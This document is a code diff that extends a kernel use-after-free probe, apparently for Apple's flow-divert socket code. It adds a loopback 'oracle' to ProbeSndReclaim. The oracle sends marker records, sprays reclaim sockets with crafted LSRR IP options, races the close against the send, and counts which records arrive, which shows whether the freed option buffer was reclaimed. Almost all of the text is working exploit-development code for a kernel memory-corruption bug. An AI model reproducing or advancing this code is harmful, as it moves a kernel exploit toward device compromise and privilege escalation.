@@ -1373,6 +1373,96 @@ void ProbeSndUAF(void) {
 }
 
 // ---------------------------------------------------------------------------
+// Loopback oracle helpers for ProbeSndReclaim.
+// Receiver gets record1 (payload 0x41) and record2 (payload 0x42) from
+// provider's flow_divert_disable flush. Reclaim pool IP_OPTIONS uses an LSRR
+// option (ipopt_dst = 127.0.0.1, option bytes after ip_pcbopts are a short
+// LSRR that ip_dooptions drops because ip_acceptsourceroute==0), so:
+//   record1 delivered        => provider used original 4-byte NOP/EOL options
+//   record1 missing, rec2 got => provider used reclaimed pool LSRR options
+//   neither                  => flow cancelled/close too early
+// ---------------------------------------------------------------------------
+#ifndef IP_RECVOPTS
+#define IP_RECVOPTS 5
+#endif
+struct snd_rxcount {
+    int total, rec1, rec2, other, opts;
+};
+static void snd_rx_drain(int rx, struct snd_rxcount *c) {
+    memset(c, 0, sizeof *c);
+    for (int i = 0; i < 256; i++) {
+        uint8_t buf[2048];
+        union {
+            struct cmsghdr align;
+            uint8_t raw[512];
+        } ctl;
+        memset(&ctl, 0, sizeof ctl);
+        struct iovec iov;
+        iov.iov_base = buf;
+        iov.iov_len = sizeof buf;
+        struct msghdr mh;
+        memset(&mh, 0, sizeof mh);
+        mh.msg_iov = &iov;
+        mh.msg_iovlen = 1;
+        mh.msg_control = ctl.raw;
+        mh.msg_controllen = sizeof ctl.raw;
+        ssize_t n = recvmsg(rx, &mh, MSG_DONTWAIT);
+        if (n < 0) break;
+        c->total++;
+        if (n >= 1 && buf[0] == 0x41) c->rec1++;
+        else if (n >= 1 && buf[0] == 0x42) c->rec2++;
+        else c->other++;
+        for (struct cmsghdr *cm = CMSG_FIRSTHDR(&mh); cm != NULL; cm = CMSG_NXTHDR(&mh, cm)) {
+            if (cm->cmsg_level == IPPROTO_IP && cm->cmsg_type == IP_RECVOPTS &&
+                cm->cmsg_len > CMSG_LEN(0)) {
+                c->opts++;
+            }
+        }
+    }
+}
+
+// One single-shot flow-divert disable on the loopback receiver, with explicit
+// IP_OPTIONS bytes. Logs setsockopt result and whether record1 was delivered.
+static void snd_loopback_single(struct sockaddr_in *dst, uint32_t group, int rx,
+                                const char *tag, const uint8_t *opts, size_t optslen) {
+    struct snd_rxcount c0;
+    snd_rx_drain(rx, &c0);
+    int u = snd_make_udp(dst, 0, 1, NULL, NULL);
+    if (u < 0) {
+        [[ProbeLog shared] log:@"snduafR: %s socket fail errno=%d", tag, errno];
+        return;
+    }
+    errno = 0;
+    int or_ = setsockopt(u, IPPROTO_IP, IP_OPTIONS, opts, (socklen_t)optslen);
+    int oe = errno;
+    [[ProbeLog shared] log:@"snduafR: %s IP_OPTIONS len=%zu ret=%d errno=%d(%s)",
+        tag, optslen, or_, oe, strerror(oe)];
+    if (or_ != 0) { close(u); return; }
+    uint8_t tok[64];
+    size_t tl = 0;
+    uint32_t zero = 0;
+    tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+    uint32_t aggb = htonl(1u << (group - 1));
+    tl += snd_put_tlv(tok + tl, 26, &aggb, 4);
+    if (setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl) != 0) {
+        [[ProbeLog shared] log:@"snduafR: %s token fail errno=%d", tag, errno];
+        close(u);
+        return;
+    }
+    static uint8_t pay1[1024];
+    memset(pay1, 0x41, sizeof pay1);
+    errno = 0;
+    ssize_t sr = sendto(u, pay1, sizeof pay1, 0, (struct sockaddr *)dst, sizeof *dst);
+    [[ProbeLog shared] log:@"snduafR: %s sendto(1024)->%zd errno=%d", tag, sr, errno];
+    usleep(100000);
+    struct snd_rxcount c;
+    snd_rx_drain(rx, &c);
+    [[ProbeLog shared] log:@"snduafR: %s rx total=%d rec1=%d rec2=%d other=%d opts_cmsg=%d",
+        tag, c.total, c.rec1, c.rec2, c.other, c.opts];
+    close(u);
+}
+
+// ---------------------------------------------------------------------------
 // ProbeSndReclaim: inp_options UAF "safe reclaim" timing test.
 // Same dangerous race as the original snduaf opt-UAF (race socket HAS
 // IP_OPTIONS), but the closer thread, immediately after close(fd) returns,
@@ -1398,14 +1488,50 @@ void ProbeSndReclaim(void) {
     if (kfd < 0) return;
     snd_send_group_init(kfd, "init");
 
+    // Loopback receiver + destination (used as an in-band oracle for whether
+    // provider's record1 carried the original options or the reclaimed pool LSRR).
+    int rx = socket(AF_INET, SOCK_DGRAM, 0);
+    if (rx < 0) {
+        [[ProbeLog shared] log:@"snduafR: rx socket fail errno=%d", errno];
+        close(kfd);
+        return;
+    }
+    struct sockaddr_in rxaddr;
+    memset(&rxaddr, 0, sizeof rxaddr);
+    rxaddr.sin_len = sizeof rxaddr;
+    rxaddr.sin_family = AF_INET;
+    rxaddr.sin_port = 0;
+    rxaddr.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+    if (bind(rx, (struct sockaddr *)&rxaddr, sizeof rxaddr) != 0) {
+        [[ProbeLog shared] log:@"snduafR: rx bind fail errno=%d", errno];
+        close(rx);
+        close(kfd);
+        return;
+    }
+    socklen_t rxl = sizeof rxaddr;
+    memset(&rxaddr, 0, sizeof rxaddr);
+    if (getsockname(rx, (struct sockaddr *)&rxaddr, &rxl) != 0) {
+        [[ProbeLog shared] log:@"snduafR: rx getsockname fail errno=%d", errno];
+        close(rx);
+        close(kfd);
+        return;
+    }
+    int rx_on = 1;
+    (void)setsockopt(rx, IPPROTO_IP, IP_RECVOPTS, &rx_on, sizeof rx_on);
+    int rx_rb = 4 << 20;
+    (void)setsockopt(rx, SOL_SOCKET, SO_RCVBUF, &rx_rb, sizeof rx_rb);
+    int rx_fl = fcntl(rx, F_GETFL, 0);
+    if (rx_fl >= 0) (void)fcntl(rx, F_SETFL, rx_fl | O_NONBLOCK);
+
     struct sockaddr_in dst;
     memset(&dst, 0, sizeof dst);
     dst.sin_len = sizeof dst;
     dst.sin_family = AF_INET;
-    dst.sin_port = htons(SND_DEFAULT_PORT);
-    dst.sin_addr.s_addr = inet_addr(SND_TEST_DEST);
+    dst.sin_port = rxaddr.sin_port;
+    dst.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
     g_snd_ifindex = snd_find_ifindex(&dst, g_snd_ifname, sizeof g_snd_ifname);
-    [[ProbeLog shared] log:@"snduafR: route ifindex=%d name=\"%s\"", g_snd_ifindex, g_snd_ifname];
+    [[ProbeLog shared] log:@"snduafR: route ifindex=%d name=\"%s\" rxport=%u",
+        g_snd_ifindex, g_snd_ifname, (unsigned)ntohs(rxaddr.sin_port)];
 
     // Find a reactive out-of-process flow-divert group (unit 1..30).
     uint32_t reactive_unit = 0;
@@ -1444,13 +1570,49 @@ void ProbeSndReclaim(void) {
     if (reactive_unit == 0) {
         [[ProbeLog shared] log:@"snduafR: no reactive unit, stop"];
         snd_write_last(@"snduafR: no reactive unit");
+        close(rx);
         close(kfd);
         return;
     }
 
+    // Build option patterns and validate the loopback oracle with single-shot
+    // flow-divert disables:
+    //   optA = original 4-byte NOP,NOP,NOP,EOL (record1 should be delivered)
+    //   g_spray_opts = 40-byte IP_OPTIONS starting with LSRR (first hop
+    //     127.0.0.1). ip_pcbopts stores the first hop in ipopt_dst (+prefix),
+    //     shortens LSRR to len 4; ip_dooptions on loopback input drops it
+    //     because net.inet.ip.accept_sourceroute == 0. So if provider uses
+    //     the reclaimed pool mbuf for record1, the receiver sees record2 only.
+    uint8_t optA[4] = { 1, 1, 1, 0 };
+    memset(g_spray_opts, 0, sizeof g_spray_opts);
+    g_spray_opts[0] = 131; /* IPOPT_LSRR */
+    g_spray_opts[1] = 8;
+    g_spray_opts[2] = 4;
+    g_spray_opts[3] = 127;
+    g_spray_opts[4] = 0;
+    g_spray_opts[5] = 0;
+    g_spray_opts[6] = 1;
+    g_spray_opts[7] = 0;
+    g_spray_opts[8] = 1;
+    g_spray_opts[9] = 1;
+    g_spray_opts[10] = 1;
+    g_spray_opts[11] = 0;
+    g_spray_opts[12] = 1;
+    g_spray_opts[13] = 1;
+    g_spray_opts[14] = 1;
+    g_spray_opts[15] = 0;
+    {
+        struct snd_rxcount rc0;
+        snd_rx_drain(rx, &rc0);
+        snd_loopback_single(&dst, reactive_unit, rx, "loopA", optA, sizeof optA);
+        snd_loopback_single(&dst, reactive_unit, rx, "loopB", g_spray_opts, sizeof g_spray_opts);
+        snd_rx_drain(rx, &rc0);
+    }
+
     // Calibration: time from tsig to SO_FLOW_DIVERT_TOKEN cleared (approx unlock).
-    static uint8_t rpay[2048];
-    memset(rpay, 0x41, sizeof rpay);
+    static uint8_t rpay1[2048], rpay2[2048];
+    memset(rpay1, 0x41, sizeof rpay1);
+    memset(rpay2, 0x42, sizeof rpay2);
     uint64_t flip_min = ~0ull, flip_max = 0, flip_sum = 0;
     int flip_n = 0;
     for (int i = 0; i < 16; i++) {
@@ -1472,8 +1634,8 @@ void ProbeSndReclaim(void) {
             continue;
         }
         uint64_t ts = snd_now_ns();
-        ssize_t s1 = sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
-        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
+        ssize_t s1 = sendto(u, rpay1, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay2, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
         uint64_t te = snd_now_ns();
         if (s1 != 1024 || s2 != 1024) {
             close(u);
@@ -1510,9 +1672,13 @@ void ProbeSndReclaim(void) {
         (unsigned long long)(flip_n ? flip_min : 0), (unsigned long long)flip_max,
         (unsigned long long)(flip_n ? flip_sum / (uint64_t)flip_n : 0)];
 
-    // Pre-create reclaim pool sockets (IP_OPTIONS is applied by closer only).
-    memset(g_spray_opts, 1, sizeof g_spray_opts); /* NOP,NOP,... */
-    g_spray_opts[sizeof(g_spray_opts) - 1] = 0;   /* ...,EOL: valid 40B IP options */
+    {
+        struct snd_rxcount rc0;
+        snd_rx_drain(rx, &rc0);
+    }
+
+    // Pre-create reclaim pool sockets (IP_OPTIONS is applied by closer only;
+    // g_spray_opts is the LSRR option pattern built above).
     int pool_ok = 0;
     for (int i = 0; i < SND_POOL_N; i++) {
         g_pool_fds[i] = socket(AF_INET, SOCK_DGRAM, 0);
@@ -1524,6 +1690,7 @@ void ProbeSndReclaim(void) {
     atomic_store(&g_c2_ns, 0);
     [[ProbeLog shared] log:@"snduafR: pool sockets ok=%d/%d", pool_ok, SND_POOL_N];
     if (pool_ok == 0) {
+        close(rx);
         close(kfd);
         return;
     }
@@ -1534,6 +1701,7 @@ void ProbeSndReclaim(void) {
     pthread_t cth;
     if (pthread_create(&cth, NULL, snd_closer_thread, NULL) != 0) {
         [[ProbeLog shared] log:@"snduafR: pthread_create closer failed"];
+        close(rx);
         close(kfd);
         return;
     }
@@ -1563,6 +1731,8 @@ void ProbeSndReclaim(void) {
     uint64_t rounds = 0, token_fail = 0, send_fail = 0, close_err = 0, inside = 0, stuck = 0;
     uint64_t cb_all[5] = {0};
     uint64_t spray_ok_sum = 0, spray_us_sum = 0, spray_n = 0, spray_zero = 0;
+    uint64_t rx_rec1 = 0, rx_rec2 = 0, rx_other = 0, rx_opts = 0;
+    uint64_t rx_both = 0, rx_r2only = 0, rx_r1only = 0, rx_none = 0;
     double t_start = snd_now_s();
     double t_end = t_start + SND_MAX_SECS;
     double t_last_log = t_start;
@@ -1609,8 +1779,8 @@ void ProbeSndReclaim(void) {
         atomic_store_explicit(&g_closer_req, myseq, memory_order_release);
 
         errno = 0;
-        ssize_t s1 = sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
-        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
+        ssize_t s1 = sendto(u, rpay1, 1024, 0, (struct sockaddr *)&dst, sizeof dst);
+        ssize_t s2 = (s1 == 1024) ? sendto(u, rpay2, 1024, 0, (struct sockaddr *)&dst, sizeof dst) : -1;
         uint64_t tret = snd_now_ns();
         if (s1 != 1024 || s2 != 1024) send_fail++;
 
@@ -1661,28 +1831,40 @@ void ProbeSndReclaim(void) {
         spray_n++;
         if (sok <= 0) spray_zero++;
 
+        // Wait for provider to flush buffered records to the loopback receiver,
+        // then drain and classify the oracle packets of this round.
+        usleep(400);
+        struct snd_rxcount rc;
+        snd_rx_drain(rx, &rc);
+        rx_rec1 += (uint64_t)rc.rec1;
+        rx_rec2 += (uint64_t)rc.rec2;
+        rx_other += (uint64_t)rc.other;
+        rx_opts += (uint64_t)rc.opts;
+        if (rc.rec1 > 0 && rc.rec2 > 0) rx_both++;
+        else if (rc.rec1 == 0 && rc.rec2 > 0) rx_r2only++;
+        else if (rc.rec1 > 0 && rc.rec2 == 0) rx_r1only++;
+        else rx_none++;
+
         if (detail_logs < 32) {
             detail_logs++;
-            [[ProbeLog shared] log:@"snduafR: r=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus spray=%.1fus sok=%d",
+            [[ProbeLog shared] log:@"snduafR: r=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus spray=%.1fus sok=%d r1=%d r2=%d",
                 rounds, (double)delay_ns / 1000.0, send_us,
                 ((double)tc0 - (double)tsig) / 1000.0, ((double)tc1 - (double)tsig) / 1000.0,
-                close_us, spray_us, sok];
+                close_us, spray_us, sok, rc.rec1, rc.rec2];
         }
 
         rounds++;
         double tn = snd_now_s();
         if (tn - t_last_log >= 1.0) {
             t_last_log = tn;
-            [[ProbeLog shared] log:@"snduafR: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+            [[ProbeLog shared] log:@"snduafR: t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu spray_avg=%.1f spray_zero=%llu rx1=%llu rx2=%llu r2only=%llu r1only=%llu both=%llu none=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
                 tn - t_start, rounds, token_fail, send_fail, close_err, inside,
                 spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero,
+                rx_rec1, rx_rec2, rx_r2only, rx_r1only, rx_both, rx_none,
                 cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
-            snd_write_last([NSString stringWithFormat:@"snduafR: t=%.0fs rounds=%llu inside=%llu sprayn=%llu spray_zero=%llu",
-                tn - t_start, rounds, inside, spray_n, spray_zero]);
+            snd_write_last([NSString stringWithFormat:@"snduafR: t=%.0fs rounds=%llu rx1=%llu rx2=%llu r2only=%llu",
+                tn - t_start, rounds, rx_rec1, rx_rec2, rx_r2only]);
         }
-        // Give the provider time to finish ip_output_list before the pool
-        // sockets' options get replaced/freed in the next round.
-        usleep(300);
     }
 
     atomic_store(&g_spray_mode, 0);
@@ -1690,9 +1872,10 @@ void ProbeSndReclaim(void) {
     atomic_fetch_add(&g_closer_req, 1);
     pthread_join(cth, NULL);
 
-    [[ProbeLog shared] log:@"snduafR: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu",
+    [[ProbeLog shared] log:@"snduafR: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu spray_avg=%.1f spray_zero=%llu rx1=%llu rx2=%llu other=%llu opts_cmsg=%llu r2only=%llu r1only=%llu both=%llu none=%llu",
         rounds, token_fail, send_fail, close_err, inside, stuck,
-        spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero];
+        spray_n ? (double)spray_ok_sum / (double)spray_n : 0.0, spray_zero,
+        rx_rec1, rx_rec2, rx_other, rx_opts, rx_r2only, rx_r1only, rx_both, rx_none];
     for (int i = 0; i < nb; i++) {
         struct snd_bstat *st = &bs[i];
         if (!st->n) continue;
@@ -1709,6 +1892,7 @@ void ProbeSndReclaim(void) {
         if (g_pool_fds[i] >= 0) close(g_pool_fds[i]);
     }
     snd_write_last(@"snduafR: done");
+    close(rx);
     close(kfd);
     [[ProbeLog shared] log:@"snduafR: end"];
 }
